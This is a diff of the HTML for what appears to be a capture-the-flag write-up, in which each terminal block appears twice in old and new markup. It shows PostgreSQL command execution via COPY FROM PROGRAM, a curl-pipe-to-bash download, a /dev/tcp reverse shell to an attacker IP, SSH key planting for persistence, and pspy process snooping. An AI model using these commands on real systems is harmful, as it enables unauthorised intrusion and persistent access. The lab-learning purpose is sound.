-<figure class="highlight sql is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">postgres=# </span><span class="operator"></span>\c service</span><br><span class="line is-out">psql (<span class="number">16.0</span> (Debian <span class="number">16.0</span><span class="number">-2</span>), server <span class="number">14.9</span> (Ubuntu <span class="number">14.9</span><span class="number">-0</span>ubuntu0<span class="number">.22</span><span class="number">.04</span><span class="number">.1</span>))</span><br><span class="line is-out">You <span class="keyword">are</span> now connected <span class="keyword">to</span> database &quot;service&quot; <span class="keyword">as</span> <span class="keyword">user</span> &quot;postgres&quot;.</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight sql is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">postgres=# </span>\c service</span>
+psql (16.0 (Debian 16.0-2), server 14.9 (Ubuntu 14.9-0ubuntu0.22.04.1))
+You are now connected to database &quot;service&quot; as user &quot;postgres&quot;.</pre></div></figure>
 <p>We can list tables inside this db using <code class="nb">\d</code></p>
-<figure class="highlight sql is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">service=# </span><span class="operator"></span>\d</span><br><span class="line is-out">              List <span class="keyword">of</span> relations</span><br><span class="line is-out"> Schema <span class="operator">|</span>     Name     <span class="operator">|</span>   Type   <span class="operator">|</span>  Owner</span><br><span class="line is-out"><span class="comment">--------+--------------+----------+----------</span></span><br><span class="line is-out"> public <span class="operator">|</span> users        <span class="operator">|</span> <span class="keyword">table</span>    <span class="operator">|</span> postgres</span><br><span class="line is-out"> public <span class="operator">|</span> users_id_seq <span class="operator">|</span> sequence <span class="operator">|</span> postgres</span><br><span class="line is-out">(<span class="number">2</span> <span class="keyword">rows</span>)</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight sql is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">service=# </span>\d</span>
+              List of relations
+ Schema |     Name     |   Type   |  Owner
+--------+--------------+----------+----------
+ public | users        | table    | postgres
+ public | users_id_seq | sequence | postgres
+(2 rows)</pre></div></figure>
 
-<figure class="highlight sql is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">service=# </span><span class="operator"></span><span class="keyword">select</span> <span class="operator">*</span> <span class="keyword">from</span> users;</span><br><span class="line is-out"> id <span class="operator">|</span> username <span class="operator">|</span>             password             <span class="operator">|</span>      description</span><br><span class="line is-out"><span class="comment">----+----------+----------------------------------+------------------------</span></span><br><span class="line is-out">  <span class="number">1</span> <span class="operator">|</span> service  <span class="operator">|</span>             <span class="operator">&lt;</span>REDACTED<span class="operator">&gt;</span>           <span class="operator">|</span> network access account</span><br><span class="line is-out">(<span class="number">1</span> <span class="type">row</span>)</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight sql is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">service=# </span>select * from users;</span>
+ id | username |             password             |      description
+----+----------+----------------------------------+------------------------
+  1 | service  |             &lt;REDACTED&gt;           | network access account
+(1 row)</pre></div></figure>
 <p>We already got this hash so that’s not interesting. However, we can read files and even run commands from inside Postgres. </p>
 <h2 id="Shell-as-Postgres"><a href="#Shell-as-Postgres" class="headerlink" title="Shell as Postgres"></a>Shell as Postgres</h2><p>We can verify that we can run commands:</p>
-<figure class="highlight sql is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">service=# </span><span class="operator"></span><span class="keyword">CREATE TABLE</span> cmd_exec(cmd_output text);</span><br><span class="line is-out"><span class="keyword">CREATE TABLE</span></span><br></pre></td></tr></table></div></figure>
+<figure class="highlight sql is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">service=# </span>CREATE TABLE cmd_exec(cmd_output text);</span>
+CREATE TABLE</pre></div></figure>
 
 <p>Run a command and save its output to the table</p>
-<figure class="highlight sql is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">service=# </span><span class="operator"></span><span class="keyword">COPY</span> cmd_exec <span class="keyword">FROM</span> PROGRAM <span class="string">&#x27;id&#x27;</span>;</span><br><span class="line is-out"><span class="keyword">COPY</span> <span class="number">1</span></span><br></pre></td></tr></table></div></figure>
+<figure class="highlight sql is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">service=# </span>COPY cmd_exec FROM PROGRAM &#x27;id&#x27;;</span>
+COPY 1</pre></div></figure>
 
 <p>Then read the table</p>
-<figure class="highlight sql is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">service=# </span><span class="operator"></span><span class="keyword">SELECT</span> <span class="operator">*</span> <span class="keyword">FROM</span> cmd_exec;</span><br><span class="line is-out">                               cmd_output</span><br><span class="line is-out"><span class="comment">------------------------------------------------------------------------</span></span><br><span class="line is-out"> uid<span class="operator">=</span><span class="number">115</span>(postgres) gid<span class="operator">=</span><span class="number">123</span>(postgres) <span class="keyword">groups</span><span class="operator">=</span><span class="number">123</span>(postgres),<span class="number">122</span>(ssl<span class="operator">-</span>cert)</span><br><span class="line is-out">(<span class="number">1</span> <span class="type">row</span>)</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight sql is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">service=# </span>SELECT * FROM cmd_exec;</span>
+                               cmd_output
+------------------------------------------------------------------------
+ uid=115(postgres) gid=123(postgres) groups=123(postgres),122(ssl-cert)
+(1 row)</pre></div></figure>
 <p>Now let’s get a reverse shell. To do this, I will use the following one liner and grab a shell from our machine then pipe it to bash to execute it</p>
-<figure class="highlight sql is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">service=# </span><span class="operator"></span><span class="keyword">DROP</span> <span class="keyword">TABLE</span> IF <span class="keyword">EXISTS</span> cmd_exec;<span class="keyword">CREATE TABLE</span> cmd_exec(cmd_output text);<span class="keyword">COPY</span> cmd_exec <span class="keyword">FROM</span> PROGRAM <span class="string">&#x27;curl &lt;http://10.8.0.210/x&gt; | bash&#x27;</span>;<span class="keyword">DROP</span> <span class="keyword">TABLE</span> IF <span class="keyword">EXISTS</span> cmd_exec</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight sql is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">service=# </span>DROP TABLE IF EXISTS cmd_exec;CREATE TABLE cmd_exec(cmd_output text);COPY cmd_exec FROM PROGRAM &#x27;curl &lt;http://10.8.0.210/x&gt; | bash&#x27;;DROP TABLE IF EXISTS cmd_exec</span></pre></div></figure>
 <p>Inside the <code class="nb">x</code> file there is a bash reverse shell</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cat x</span><br><span class="line is-out">#!/bin/bash</span><br><span class="line is-out">bash -i &gt;&amp; /dev/tcp/10.8.0.210/443 0&gt;&amp;1</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cat x</span>
+#!/bin/bash
+bash -i &gt;&amp; /dev/tcp/10.8.0.210/443 0&gt;&amp;1</pre></div></figure>
 <p>Now, all we need to do is to setup Netcat listener and a Python server, then run the above one-liner. And we got a shell as the user <code class="nb">postgres</code></p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nc -nlvp 443</span><br><span class="line is-out">listening on [any] 443 ...</span><br><span class="line is-out">connect to [10.8.0.210] from (UNKNOWN) [10.10.78.92] 34228</span><br><span class="line is-out">bash: cannot set terminal process group (1025): Inappropriate ioctl for device</span><br><span class="line is-out">bash: no job control in this shell</span><br><span class="line is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql/14/main$ </span>whoami</span><br><span class="line is-out">postgres</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nc -nlvp 443</span>
+listening on [any] 443 ...
+connect to [10.8.0.210] from (UNKNOWN) [10.10.78.92] 34228
+bash: cannot set terminal process group (1025): Inappropriate ioctl for device
+bash: no job control in this shell
+<span class="is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql/14/main$ </span>whoami</span>
+postgres</pre></div></figure>
 <p>Let’s stabilize our shell and grab the user flag</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>python3 -c &#x27;import pty;pty.spawn(&quot;/bin/bash&quot;)&#x27;</span><br><span class="line is-out">&lt;sql$ python3 -c &#x27;import pty;pty.spawn(&quot;/bin/bash&quot;)&#x27;</span><br><span class="line is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>export TERM=xterm</span><br><span class="line is-out">export TERM=xterm</span><br><span class="line is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>^Z</span><br><span class="line is-out">[1]  + 5861 suspended  nc -nlvp 443</span><br><span class="line is-cmd"><span class="m-prompt">➜  </span>stty raw -echo;fg</span><br><span class="line is-out">[1]  + 5861 continued  nc -nlvp 443</span><br><span class="line is-out"></span><br><span class="line is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>ls</span><br><span class="line is-out">14  user.txt</span><br><span class="line is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>cat user.txt</span><br><span class="line is-out">VL&#123;REDATCED&#125;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>python3 -c &#x27;import pty;pty.spawn(&quot;/bin/bash&quot;)&#x27;</span>
+&lt;sql$ python3 -c &#x27;import pty;pty.spawn(&quot;/bin/bash&quot;)&#x27;
+<span class="is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>export TERM=xterm</span>
+export TERM=xterm
+<span class="is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>^Z</span>
+[1]  + 5861 suspended  nc -nlvp 443
+<span class="is-cmd"><span class="m-prompt">$ </span>stty raw -echo;fg</span>
+[1]  + 5861 continued  nc -nlvp 443
+
+<span class="is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>ls</span>
+14  user.txt
+<span class="is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>cat user.txt</span>
+VL&#123;REDATCED&#125;</pre></div></figure>
 <p>for a better shell, you can add your ssh key in the home directory of the postgres user and ssh in</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>mkdir .ssh</span><br><span class="line is-out">mkdir .ssh</span><br><span class="line is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>cd .ssh</span><br><span class="line is-out">cd .ssh</span><br><span class="line is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql/.ssh$ </span>echo &#x27;YOUR SSH PUB KEY HERE&#x27; &gt; authorized_keys</span><br><span class="line is-out">&lt;B2pA3qlSjqD8AE= serioton@eternal&#x27; &gt; authorized_keys</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>mkdir .ssh</span>
+mkdir .ssh
+<span class="is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql$ </span>cd .ssh</span>
+cd .ssh
+<span class="is-cmd"><span class="m-prompt">postgres@slonik:/var/lib/postgresql/.ssh$ </span>echo &#x27;YOUR SSH PUB KEY HERE&#x27; &gt; authorized_keys</span>
+&lt;B2pA3qlSjqD8AE= serioton@eternal&#x27; &gt; authorized_keys</pre></div></figure>
 
 <hr>
 <h2 id="PrivEsc"><a href="#PrivEsc" class="headerlink" title="PrivEsc"></a>PrivEsc</h2><p>Let’s download <code class="nb">pspy64</code> and execute it on the target machine</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">postgres@slonik:~$ </span>cd /dev/shm/</span><br><span class="line is-cmd"><span class="m-prompt">postgres@slonik:/dev/shm$ </span>wget http://10.8.0.210/pspy64</span><br><span class="line is-out">--2023-11-02 13:01:59--  http://10.8.0.210/pspy64</span><br><span class="line is-out">Connecting to 10.8.0.210:80... connected.</span><br><span class="line is-out">HTTP request sent, awaiting response... 200 OK</span><br><span class="line is-out">Length: 3104768 (3.0M) [application/octet-stream]</span><br><span class="line is-out">Saving to: ‘pspy64’</span><br><span class="line is-out"></span><br><span class="line is-out">pspy64                    100%[===================================&gt;]   2.96M   645KB/s    in 4.8s</span><br><span class="line is-out"></span><br><span class="line is-out">2023-11-02 13:02:04 (630 KB/s) - ‘pspy64’ saved [3104768/3104768]</span><br><span class="line is-out"></span><br><span class="line is-cmd"><span class="m-prompt">postgres@slonik:/dev/shm$ </span>chmod +x pspy64</span><br><span class="line is-cmd"><span class="m-prompt">postgres@slonik:/dev/shm$ </span>./pspy64</span><br><span class="line is-out">pspy - version: v1.2.1 - Commit SHA: f9e6a1590a4312b9faa093d8dc84e19567977a6d</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">     ██▓███    ██████  ██▓███ ▓██   ██▓</span><br><span class="line is-out">    ▓██░  ██▒▒██    ▒ ▓██░  ██▒▒██  ██▒</span><br><span class="line is-out">    ▓██░ ██▓▒░ ▓██▄   ▓██░ ██▓▒ ▒██ ██░</span><br><span class="line is-out">    ▒██▄█▓▒ ▒  ▒   ██▒▒██▄█▓▒ ▒ ░ ▐██▓░</span><br><span class="line is-out">    ▒██▒ ░  ░▒██████▒▒▒██▒ ░  ░ ░ ██▒▓░</span><br><span class="line is-out">    ▒▓▒░ ░  ░▒ ▒▓▒ ▒ ░▒▓▒░ ░  ░  ██▒▒▒</span><br><span class="line is-out">    ░▒ ░     ░ ░▒  ░ ░░▒ ░     ▓██ ░▒░</span><br><span class="line is-out">    ░░       ░  ░  ░  ░░       ▒ ▒ ░░</span><br><span class="line is-out">                   ░           ░ ░</span><br><span class="line is-out">                               ░ ░</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">postgres@slonik:~$ </span>cd /dev/shm/</span>
+<span class="is-cmd"><span class="m-prompt">postgres@slonik:/dev/shm$ </span>wget http://10.8.0.210/pspy64</span>
+--2023-11-02 13:01:59--  http://10.8.0.210/pspy64
+Connecting to 10.8.0.210:80... connected.
+HTTP request sent, awaiting response... 200 OK
+Length: 3104768 (3.0M) [application/octet-stream]
+Saving to: ‘pspy64’
+
+pspy64                    100%[===================================&gt;]   2.96M   645KB/s    in 4.8s
+
+2023-11-02 13:02:04 (630 KB/s) - ‘pspy64’ saved [3104768/3104768]
+
+<span class="is-cmd"><span class="m-prompt">postgres@slonik:/dev/shm$ </span>chmod +x pspy64</span>
+<span class="is-cmd"><span class="m-prompt">postgres@slonik:/dev/shm$ </span>./pspy64</span>
+pspy - version: v1.2.1 - Commit SHA: f9e6a1590a4312b9faa093d8dc84e19567977a6d
+
+
+     ██▓███    ██████  ██▓███ ▓██   ██▓
+    ▓██░  ██▒▒██    ▒ ▓██░  ██▒▒██  ██▒
+    ▓██░ ██▓▒░ ▓██▄   ▓██░ ██▓▒ ▒██ ██░
+    ▒██▄█▓▒ ▒  ▒   ██▒▒██▄█▓▒ ▒ ░ ▐██▓░
+    ▒██▒ ░  ░▒██████▒▒▒██▒ ░  ░ ░ ██▒▓░
+    ▒▓▒░ ░  ░▒ ▒▓▒ ▒ ░▒▓▒░ ░  ░  ██▒▒▒
+    ░▒ ░     ░ ░▒  ░ ░░▒ ░     ▓██ ░▒░
+    ░░       ░  ░  ░  ░░       ▒ ▒ ░░
+                   ░           ░ ░
+                               ░ ░</pre></div></figure>
 
 <p>pspy reveals something interesting: there is a backup script located at <code class="nb">/usr/bin/backup</code> running as root every couple of minutes</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">2023/11/02 13:03:02 CMD: UID=0     PID=1197   | /usr/lib/postgresql/14/bin/pg_basebackup -h /var/run/postgresql -U postgres -D /opt/backups/current/</span><br><span class="line">2023/11/02 13:03:02 CMD: UID=115   PID=1196   | postgres: 14/main: walsender postgres [local] streaming 0/760000D8</span><br><span class="line">2023/11/02 13:03:02 CMD: UID=0     PID=1198   |</span><br><span class="line">2023/11/02 13:03:02 CMD: UID=0     PID=1199   | /bin/bash /usr/bin/backup</span><br><span class="line">2023/11/02 13:03:03 CMD: UID=0     PID=1202   | /bin/bash /usr/bin/backup</span><br><span class="line">2023/11/02 13:03:03 CMD: UID=0     PID=1201   | /bin/bash /usr/bin/backup</span><br><span class="line">2023/11/02 13:03:03 CMD: UID=0     PID=1200   | /bin/bash /usr/bin/backup</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>2023/11/02 13:03:02 CMD: UID=0     PID=1197   | /usr/lib/postgresql/14/bin/pg_basebackup -h /var/run/postgresql -U postgres -D /opt/backups/current/
+2023/11/02 13:03:02 CMD: UID=115   PID=1196   | postgres: 14/main: walsender postgres [local] streaming 0/760000D8
+2023/11/02 13:03:02 CMD: UID=0     PID=1198   |
+2023/11/02 13:03:02 CMD: UID=0     PID=1199   | /bin/bash /usr/bin/backup
+2023/11/02 13:03:03 CMD: UID=0     PID=1202   | /bin/bash /usr/bin/backup
+2023/11/02 13:03:03 CMD: UID=0     PID=1201   | /bin/bash /usr/bin/backup
